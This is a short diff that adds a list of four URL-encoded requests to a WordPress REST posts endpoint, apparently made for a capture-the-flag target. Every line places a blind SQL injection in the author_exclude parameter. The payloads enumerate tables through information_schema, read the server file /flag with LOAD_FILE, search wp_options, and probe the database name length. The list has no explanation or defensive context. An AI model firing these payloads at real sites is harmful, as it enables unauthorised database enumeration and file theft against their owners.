@@ -1,0 +1,4 @@
+q1	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20information_schema.tables%20WHERE%20table_schema%3Ddatabase()%20AND%20table_name%20LIKE%20'%25flag%25')%3E0--%20-
+q2	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20LOAD_FILE('%2Fflag'))%20IS%20NOT%20NULL--%20-
+q3	/wp/v2/posts/999999?author_exclude=0)%20AND%20(SELECT%20COUNT(*)%20FROM%20wp_options%20WHERE%20option_name%20LIKE%20'%25flag%25')%3E0--%20-
+q4	/wp/v2/posts/999999?author_exclude=0)%20AND%20LENGTH(database())%3E0--%20-
